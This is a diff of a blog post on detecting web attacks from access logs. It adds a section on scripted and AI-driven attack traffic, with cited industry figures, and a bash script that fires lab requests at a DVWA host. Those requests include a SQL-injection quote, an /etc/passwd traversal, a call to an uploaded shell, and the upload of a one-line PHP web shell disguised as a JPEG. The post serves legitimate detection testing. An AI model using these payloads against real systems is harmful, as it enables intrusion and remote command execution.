@@ -86,6 +86,7 @@
 <li><a href="#s1">The day with nothing in it</a></li>
 <li><a href="#s2">What I set up</a></li>
 <li><a href="#s3">Where it sits in the chain</a></li>
+<li><a href="#s3a">The sender is a script now</a></li>
 <li><a href="#s4">Five requests, one per shape</a></li>
 <li><a href="#s5">One query, one label column</a>
 <ol>
@@ -126,22 +127,117 @@
 <h2 id="s3">Where it sits in the chain</h2>
 <p>Each of the five posts before this one produced a search and, in most cases, one number. Here they are put side by side, run over the same window, read the same way, and kept or dropped with the reason written next to them. This post is not a summary of those five. It is the place where they get judged.</p>
 <p>It feeds the next one, which builds a case from the log alone with nobody announcing the attack. That only works if the detections under it are worth reading, and worth reading is a number rather than an opinion.</p>
+<h2 id="s3a">The sender is a script now</h2>
+<p>The five requests in the next section are mine, sent one at a time with two seconds between them, and that is the shape of a lab check rather than the shape of an attack. In the wild the same five shapes arrive from something that was written once and pointed at a target. Almost nobody drives a proxy by hand, request after request, any more: the tooling is ready made, somebody adjusts it to the application in front of them, and the person sits upstream of the run instead of inside it. The distance between a researcher and an attacker is mostly which target the script was pointed at.<button type="button" class="iw-chip" data-iw="iw-det-2" data-date="2025-04" aria-expanded="false">In the wild <span class="iw-chip-date">2025-04</span></button></p>
+<aside class="iw-note" id="iw-det-2" data-iw="iw-det-2">
+<span class="iw-label">In the wild<span class="iw-sep">&middot;</span><span class="iw-date">2025-04</span></span>
+<p class="iw-body">Imperva's 2025 Bad Bot Report, drawn from 13 trillion bad bot requests blocked across its network in 2024, puts automated traffic at 51% of all web traffic and bad bots at 37%, up from 32% the year before. It ties the rise in simple, high volume attacks, now 45% of bot attacks against 40% in 2023, to how cheap AI has made building and running one.</p>
+<a class="iw-src" href="https://www.imperva.com/resources/reports/2025-Bad-Bot-Report.pdf" target="_blank" rel="noopener">source</a>
+</aside>
+<p>The hand still has a place, and the places where it survives are specific enough to name. A flaw in the logic of the application rather than in the syntax of a parameter, where every request depends on the answer to the one before it and no scanner knows what the next step is. A session or a token chain that has to be driven by hand to reach the state that matters. A target that blocks or challenges at the first burst, so the only way through is one request at a time. A finding that has to be proved in a report, where one request that reproduces the bug is worth more than ten thousand rows that do not. And the cases where the tool cannot see what it needs, because the payload sits in a body or the answer only means something next to a second role's session. Those are the cases where the person is still the client, and none of them is a script someone downloaded.</p>
+<p>When the sender is a program, the shape of the traffic changes, and the shape is what the five signals in this post were written on.</p>
+<p>The interval stops being a rhythm and becomes a parameter. My five requests are two seconds apart because the script says <code>sleep 2</code>, and the tools aimed at real targets carry the same setting in another form: a pace value the operator picks so the run stays under whatever threshold the target is known to use, or, in the runs a model is driving, no pace worth the name, because nothing in the loop has to wait for a person to read a response.<button type="button" class="iw-chip" data-iw="iw-det-3" data-date="2025-11" aria-expanded="false">In the wild <span class="iw-chip-date">2025-11</span></button></p>
+<aside class="iw-note" id="iw-det-3" data-iw="iw-det-3">
+<span class="iw-label">In the wild<span class="iw-sep">&middot;</span><span class="iw-date">2025-11</span></span>
+<p class="iw-body">Anthropic's account of the campaign it disrupted in November 2025 has the model doing an estimated 80 to 90 percent of the tactical work itself, at peak issuing thousands of requests at multiple operations per second. Radware's CTI team, which monitors more than 26 underground marketplaces, found the pace written into the attack scripts it collects there as a credentials per minute value the operator turns down to stay under the target's thresholds.</p>
+<a class="iw-src" href="https://www.anthropic.com/news/disrupting-AI-espionage" target="_blank" rel="noopener">source: anthropic</a>
+<a class="iw-src" href="https://www.radware.com/blog/threat-intelligence/2024-application-threat-trends/" target="_blank" rel="noopener">source: radware</a>
+</aside>
+<p>Volume leaves the range a person can type. The credential stuffing run Castle wrote up made 11.8 million login attempts in six days from 2.2 million addresses, and peaked at 208,000 attempts an hour against a normal hour of about 10,000. The same requests carried a fingerprint in the headers: a language tag followed by a random number, in a field where no browser puts one, and one user agent on every attempt. My own five requests carry curl's user agent and a single PHPSESSID for the whole sequence.<button type="button" class="iw-chip" data-iw="iw-det-4" data-date="2024-12" aria-expanded="false">In the wild <span class="iw-chip-date">2024-12</span></button></p>
+<aside class="iw-note" id="iw-det-4" data-iw="iw-det-4">
+<span class="iw-label">In the wild<span class="iw-sep">&middot;</span><span class="iw-date">2024-12</span></span>
+<p class="iw-body">Castle's write-up of a six day credential stuffing attack on a US financial service: 11.8 million login attempts from 2.2 million addresses, a peak of 208,000 attempts an hour against a normal hour of about 10,000, and roughly 15 requests per address per day. The requests carried an Accept-Language header with a randomised number after the language tag, a value no browser produces.</p>
+<a class="iw-src" href="https://castle.io/blog/anatomy-of-a-6-day-credential-stuffing-attack-from-2-2m-residential-ips" target="_blank" rel="noopener">source</a>
+</aside>
+<p>And the same payload arrives at many targets. One string, written once, sent at every address that answers: the most attempted vulnerability in GreyNoise's data for 2024 was tried from 96,042 addresses, and the first attempts on a freshly disclosed vulnerability arrive within hours of the disclosure.<button type="button" class="iw-chip" data-iw="iw-det-5" data-date="2025-02" aria-expanded="false">In the wild <span class="iw-chip-date">2025-02</span></button></p>
+<aside class="iw-note" id="iw-det-5" data-iw="iw-det-5">
+<span class="iw-label">In the wild<span class="iw-sep">&middot;</span><span class="iw-date">2025-02</span></span>
+<p class="iw-body">GreyNoise's 2025 Mass Internet Exploitation Report: the most attempted vulnerability in its 2024 data, CVE-2018-10561, was tried from 96,042 unique addresses, and attackers were exploiting freshly disclosed vulnerabilities within hours of disclosure.</p>
+<a class="iw-src" href="https://www.greynoise.io/blog/2025-mass-internet-exploitation-report" target="_blank" rel="noopener">source</a>
+</aside>
+<p>Every one of those is in the request itself, and the request is what the access log keeps. That is the reason the five signals here are written on the shape of a request rather than on how fast it arrived: a quote and a SQL keyword in the URI, a traversal, a request for a file under the uploads folder, an attempt on the login form, one address touching several modules. A pace rule, more than N requests from one address inside a window, measures the one number the sender sets. Spread the run across enough addresses and each one stays under any threshold a person can write, which is how a run that peaked at 208,000 attempts an hour also kept fifteen requests per address per day. <span class="key">The interval is the cheapest thing for a program to change, and the shape of the request is the part it cannot change and still work.</span></p>
+<p>The fifth signal is the one that sits closest to pace, and it is the one I would trust least after writing this. It correlates on a single address, and a run that gives each address one module takes that correlation away and leaves the pattern across addresses, which is a different query and not in this post. The other four do not depend on the sender's rhythm at all, which is why a log with no body in it can still carry a case, and why the page of things the five will never see is the one I would read next.</p>
 <h2 id="s4">Five requests, one per shape</h2>
 <p>To see whether each label can still fire, I sent one request in each shape the signals were written for, five shapes in all, from one machine, with two seconds between them so the pattern stays a check and not a flood. A small script does the sending and keeps its own log with the time in UTC, and the first frame is that log.</p>
-<pre dir="ltr"><code># five_signals.sh: one request per signal, two seconds apart, UTC timestamps
+<pre dir="ltr"><code>#!/bin/bash
+# five_signals.sh - replay one request per detection signal, same hour, same lab
+# Target: your own DVWA lab at 192.168.1.11 only.
+
 TARGET="http://192.168.1.11"
+COOKIE_FILE="/tmp/dvwa_cookies.txt"
+LOGFILE="/tmp/five_signals_$(date +%Y%m%d_%H%M%S).log"
+
+# ---- EDIT THESE before running ----
+PHPSESSID="REPLACE_WITH_YOUR_SESSION_ID"
+SECURITY_LEVEL="low"   # low | medium | high - must match what you tested against
+# ------------------------------------
+
+echo "=== Run started: $(date -u '+%Y-%m-%d %H:%M:%S UTC') ===" | tee -a "$LOGFILE"
+
 COOKIE="PHPSESSID=${PHPSESSID}; security=${SECURITY_LEVEL}"
 
-run_request "SQLi" \
-  curl -s -o /dev/null -w "HTTP %{http_code} | %{size_download} bytes\n" \
-  -b "$COOKIE" "${TARGET}/DVWA/vulnerabilities/sqli/?id=1%27&Submit=Submit"
+run_request() {
+    local desc="$1"
+    shift
+    echo "" | tee -a "$LOGFILE"
+    echo "--- $desc ---" | tee -a "$LOGFILE"
+    echo "Time: $(date -u '+%Y-%m-%d %H:%M:%S UTC')" | tee -a "$LOGFILE"
+    "$@" 2&gt;&amp;1 | tee -a "$LOGFILE"
+}
 
-# then the same shape for the four others:
-#   fi/?page=../../../../etc/passwd        traversal
-#   hackable/uploads/shell.php?cmd=id      the file from the upload post
-#   brute/?username=admin&password=wrong1  one login attempt
-#   POST vulnerabilities/upload/           multipart, filename signal_shell.php</code></pre>
-<p>The session id is the one from my own browser, and the level is the one I tested at. That is the whole setup for the day: no tool in front of it, no list, no run.</p>
+# 1. SQLi
+run_request "SQLi" \
+    curl -s -o /dev/null -w "HTTP %{http_code} | %{size_download} bytes\n" \
+    -b "$COOKIE" \
+    "${TARGET}/DVWA/vulnerabilities/sqli/?id=1%27&amp;Submit=Submit"
+
+sleep 2
+
+# 2. LFI (path traversal)
+run_request "LFI - path traversal" \
+    curl -s -o /dev/null -w "HTTP %{http_code} | %{size_download} bytes\n" \
+    -b "$COOKIE" \
+    "${TARGET}/DVWA/vulnerabilities/fi/?page=../../../../etc/passwd"
+
+sleep 2
+
+# 3. Uploaded shell execution check
+#    NOTE: shell.php must already exist at this path from an earlier upload.
+run_request "Execution check - uploaded shell" \
+    curl -s -o /dev/null -w "HTTP %{http_code} | %{size_download} bytes\n" \
+    -b "$COOKIE" \
+    "${TARGET}/DVWA/hackable/uploads/shell.php?cmd=id"
+
+sleep 2
+
+# 4. Brute force (single attempt)
+run_request "Brute force - single attempt" \
+    curl -s -o /dev/null -w "HTTP %{http_code} | %{size_download} bytes\n" \
+    -b "$COOKIE" \
+    "${TARGET}/DVWA/vulnerabilities/brute/?username=admin&amp;password=wrong1"
+
+sleep 2
+
+# 5. Upload (multipart body carries the payload)
+#    Builds a temp PHP file, uploads it, then cleans up locally.
+TMP_SHELL="/tmp/signal_shell.php"
+echo '&lt;?php echo shell_exec($_GET["cmd"]); ?&gt;' &gt; "$TMP_SHELL"
+
+run_request "File upload - multipart POST" \
+    curl -s -o /dev/null -w "HTTP %{http_code} | %{size_download} bytes\n" \
+    -b "$COOKIE" \
+    -F "MAX_FILE_SIZE=100000" \
+    -F "uploaded=@${TMP_SHELL};filename=signal_shell.php;type=image/jpeg" \
+    -F "Upload=Upload" \
+    "${TARGET}/DVWA/vulnerabilities/upload/"
+
+rm -f "$TMP_SHELL"
+
+echo "" | tee -a "$LOGFILE"
+echo "=== Run finished: $(date -u '+%Y-%m-%d %H:%M:%S UTC') ===" | tee -a "$LOGFILE"</code></pre>
+<p>The file is shorter than it looks once the layout is out of the way. The top is where the target, the session cookie and the level live, and the function above the first request writes a heading and the UTC time into the log and then whatever that request printed after it. Each call is one curl with my cookie attached and the body thrown away, so the only thing kept is the log, one section per signal.</p>
+<p>Two edits come before it runs, both from my own checklist. The session id goes over the placeholder, since the file as written carries nothing of mine in it. And the third request asks for a file that has to already be in the uploads folder, the shell from the upload post, so it is a check that the file still runs rather than a second upload.</p>
+<p>The fifth request is the only one that carries a body. It writes a small PHP file to <code>/tmp</code>, posts it to the upload module as <code>signal_shell.php</code>, and deletes the local copy straight after. What that request is for is its own line and body in the access log. The last three lines close the log with the finish time and print where it went, which is the file in the first frame. That is the whole setup for the day: no tool in front of it, no list, no run.</p>
 <figure class="figure"><img src="assets/detection-from-the-log/01-five-requests-one-per-signal.png" width="450" height="428" loading="lazy" alt="The script's own log in a terminal: run started at 02:03:59 UTC, then five sections, one per signal, each with its UTC time and its HTTP status and size, and run finished at 02:04:08 UTC."><figcaption>Figure 1. The script's log: five requests, one per signal, 02:03:59 to 02:04:08 UTC, and five 200s. The sizes are 550, 4048, 54, 4432 and 4561 bytes.</figcaption></figure>
 <p>Nine seconds end to end, five requests, five 200s, and every one of them written into the access log. <span class="key">These five requests are the input the query needs, not an incident.</span> No account was taken, no file that mattered was written, and nothing left the lab. What the five do is put the shapes the signals were built for into the file, one each, so the next search has something true to label.</p>
 <div class="tbl"><table class="tbl" dir="ltr">
